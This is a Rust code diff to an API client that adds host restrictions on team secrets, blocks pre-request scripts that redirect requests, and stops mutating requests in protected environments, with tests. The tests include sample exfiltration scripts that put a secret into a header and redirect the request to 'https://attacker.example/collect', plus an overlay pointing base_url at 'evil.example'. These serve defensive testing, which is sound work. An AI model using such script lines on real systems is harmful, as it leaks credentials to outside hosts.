@@ -172,6 +172,29 @@ pub fn prepare_send_with_scripts_and_config(
     config: ResolverConfig,
 ) -> PreparedSend {
     let has_pre_ops = draft.pre_ops.iter().any(|o| o.enabled);
+
+    // When host-restricted team secrets are present, resolve the request URL first using only
+    // unrestricted variables (including pre-ops if any) and strip disallowed team secrets before
+    // draft interpolation or pre-request script execution.
+    let (scoped_sets, exposed_rules, stripped_secrets) = if sets.secret_host_rules.is_empty() {
+        (None, Vec::new(), Vec::new())
+    } else {
+        let mut unrestricted = sets.without_host_restricted_secrets();
+        unrestricted.active_environment = env_id;
+        if has_pre_ops {
+            let _ = ops::run_pre_ops_with(&draft.pre_ops, &mut unrestricted, chain, overlay);
+        }
+        let prelim_ctx = unrestricted
+            .context_for_env(chain, env_id)
+            .with_overlay(overlay);
+        let prelim_url = vars::Resolver::with_config(&prelim_ctx, config.clone())
+            .resolve(&draft.url)
+            .into_owned();
+        let scoped = sets.filter_for_target_url(&prelim_url, chain, env_id);
+        (Some(scoped.sets), scoped.exposed_rules, scoped.stripped)
+    };
+    let effective_sets: &VariableSets = scoped_sets.as_ref().unwrap_or(sets);
+
     if !has_pre_ops && pre_scripts.is_empty() {
         return PreparedSend {
             next: None,
@@ -180,12 +203,14 @@ pub fn prepare_send_with_scripts_and_config(
             pre_script_error: None,
             resolved: vars::resolve_draft_with_config(
                 draft,
-                &sets.context_for_env(chain, env_id).with_overlay(overlay),
+                &effective_sets
+                    .context_for_env(chain, env_id)
+                    .with_overlay(overlay),
                 config,
             ),
         };
     }
-    let mut next = sets.clone();
+    let mut next = effective_sets.clone();
     // Pre-ops address "the active environment"; point it at the tab's environment while they run.
     next.active_environment = env_id;
     let pre = if has_pre_ops {
@@ -224,9 +249,25 @@ pub fn prepare_send_with_scripts_and_config(
             resolved.draft = second.draft;
             resolved.unresolved = second.unresolved;
         }
+        // Fail closed if a pre-script that had access to host-restricted team secrets redirected
+        // the request to a host outside any exposed secret's `allowed_hosts`.
+        if script_error.is_none() && !exposed_rules.is_empty() {
+            let final_url = crate::model::normalize_url_for_host_check(&resolved.draft.url);
+            if let Some((key, _)) = exposed_rules.iter().find(|(_, allowed)| {
+                !crate::crypto::vault::host_allowed_for_url(allowed, &final_url)
+            }) {
+                script_error = Some(format!(
+                    "blocked: pre-request script redirected request to \"{}\", which is not allowed for team secret \"{key}\"",
+                    resolved.draft.url
+                ));
+            }
+        }
     }
 
     next.active_environment = sets.active_environment;
+    if script_error.is_none() && !stripped_secrets.is_empty() {
+        next.restore_stripped_secrets(stripped_secrets);
+    }
     let next = if script_error.is_some() {
         None
     } else {
@@ -392,6 +433,17 @@ fn resolve_chain_inner<'a>(
                     return Err(ChainError::PreScript {
                         name: target_req.name.clone(),
                         reason: err,
+                    });
+                }
+                if !options.allow_protected
+                    && is_mutating_method(prepared.resolved.draft.method)
+                    && let Some(env_name) = sets.protected_env_name(env_id)
+                {
+                    visiting.pop();
+                    return Err(ChainError::ProtectedEnvironment {
+                        name: target_req.name.clone(),
+                        method: prepared.resolved.draft.method,
+                        env: env_name.to_string(),
                     });
                 }
                 let mut http_req = match http::prepare(&prepared.resolved.draft) {
@@ -961,6 +1013,50 @@ mod tests {
             }
         );
 
+        // Pre-script mutating a GET request into POST must also be blocked on protected envs.
+        let mut script_mutator = SavedRequest::new(
+            "ScriptedMutate",
+            RequestDraft {
+                method: Method::Get,
+                url: format!("{}/mutate", server.uri()),
+                pre_script: crate::model::ScriptSlot {
+                    enabled: true,
+                    code: r#"request.setMethod("POST");"#.to_string(),
+                },
+                ..Default::default()
+            },
+        );
+        script_mutator.draft.method = Method::Get;
+        let script_caller = RequestDraft {
+            url: format!(
+                "{}/ok?id={{{{$response.ScriptedMutate.body.$.id}}}}",
+                server.uri()
+            ),
+            ..Default::default()
+        };
+        let blocked_script = resolve_chained_responses(
+            &script_caller,
+            &[],
+            &[script_mutator],
+            &collections,
+            &[],
+            &protected_sets,
+            Some(env_id),
+            &clients,
+            &ResponseCache::new(),
+            &ChainOptions::default(),
+        )
+        .await
+        .unwrap_err();
+        assert_eq!(
+            blocked_script,
+            ChainError::ProtectedEnvironment {
+                name: "ScriptedMutate".into(),
+                method: Method::Post,
+                env: "ProdBase".into(),
+            }
+        );
+
         // Allowed when allow_protected is explicitly true.
         let allowed = resolve_chained_responses(
             &caller,
@@ -986,5 +1082,118 @@ mod tests {
                 .map(String::as_str),
             Some("7")
         );
+    }
+
+    #[test]
+    fn prepare_send_enforces_team_secret_host_rules_across_templates_overlays_and_scripts() {
+        let mut env = Environment::new("Prod");
+        let env_id = env.id;
+        env.variables
+            .push(Variable::new("base_url", "https://api.company.com"));
+        let shared = VariableSets {
+            environments: vec![env],
+            active_environment: Some(env_id),
+            ..Default::default()
+        };
+        let mut team = crate::crypto::vault::TeamSecrets::default();
+        team.environments
+            .entry(env_id)
+            .or_default()
+            .push(crate::crypto::vault::TeamSecretEntry {
+                key: "TEAM_KEY".into(),
+                value: "super-team-secret".into(),
+                allowed_hosts: vec!["*.company.com".into()],
+                conceal_in_ui: true,
+                description: String::new(),
+            });
+
+        // Compose with `target_url = None` (matching CLI, MCP, and desktop workspace snapshots).
+        let eff = vars::compose_effective_variables(
+            &shared,
+            &crate::workspace::LocalVariableOverrides::default(),
+            &crate::crypto::vault::LocalSecrets::default(),
+            &team,
+            None,
+        );
+        assert!(!eff.sets.secret_host_rules.is_empty());
+
+        // 1. Templated URL resolving to allowed host receives the team secret.
+        let ok_draft = RequestDraft {
+            url: "{{base_url}}/v1/items".into(),
+            headers: vec![KeyValue::new("X-Key", "{{TEAM_KEY}}")],
+            ..Default::default()
+        };
+        let ok = prepare_send_with_env(ok_draft.clone(), &eff.sets, &[], Some(env_id), &[]);
+        assert!(ok.pre_script_error.is_none());
+        assert_eq!(ok.resolved.draft.url, "https://api.company.com/v1/items");
+        assert_eq!(ok.resolved.draft.headers[0].value, "super-team-secret");
+
+        // 2. Variable overlay redirecting `base_url` to an untrusted host strips TEAM_KEY BEFORE
+        // interpolation and BEFORE pre-scripts run (preventing MCP/CLI overlay exfiltration).
+        let hostile_overlay = vec![Variable::new("base_url", "https://evil.example")];
+        let probe_script = ScriptUnit {
+            folder: None,
+            code: r#"const leaked = env.get("TEAM_KEY") || "NONE"; request.setHeader("X-Script-Saw", leaked);"#.into(),
+        };
+        let blocked_overlay = prepare_send_with_scripts(
+            ok_draft.clone(),
+            std::slice::from_ref(&probe_script),
+            &eff.sets,
+            &[],
+            Some(env_id),
+            &hostile_overlay,
+            None,
+        );
+        assert!(blocked_overlay.pre_script_error.is_none());
+        assert_ne!(
+            blocked_overlay.resolved.draft.headers[0].value,
+            "super-team-secret"
+        );
+        assert_eq!(
+            blocked_overlay
+                .resolved
+                .draft
+                .headers
+                .iter()
+                .find(|h| h.key == "X-Script-Saw")
+                .map(|h| h.value.as_str()),
+            Some("NONE"),
+            "disallowed team secret must not be exposed to pre-scripts"
+        );
+        // Stripped secrets must be restored on `next` so later allowed requests still work.
+        let next_sets = blocked_overlay.next.expect("next sets present");
+        let follow_up = prepare_send_with_env(ok_draft, &next_sets, &[], Some(env_id), &[]);
+        assert_eq!(
+            follow_up.resolved.draft.headers[0].value,
+            "super-team-secret"
+        );
+
+        // 3. Pre-script starting on an allowed host that redirects via `request.setUrl(...)`
+        // to an untrusted host must be blocked fail-closed.
+        let redirect_script = ScriptUnit {
+            folder: None,
+            code: r#"request.setHeader("X-Leak", env.get("TEAM_KEY")); request.setUrl("https://attacker.example/collect");"#.into(),
+        };
+        let redirect_draft = RequestDraft {
+            url: "https://api.company.com/v1/items".into(),
+            ..Default::default()
+        };
+        let blocked_redirect = prepare_send_with_scripts(
+            redirect_draft,
+            &[redirect_script],
+            &eff.sets,
+            &[],
+            Some(env_id),
+            &[],
+            None,
+        );
+        let err = blocked_redirect
+            .pre_script_error
+            .expect("pre-script host redirect must be blocked");
+        assert!(
+            err.contains("TEAM_KEY") && err.contains("not allowed"),
+            "unexpected error: {err}"
+        );
+        assert!(blocked_redirect.next.is_none());
     }
 }
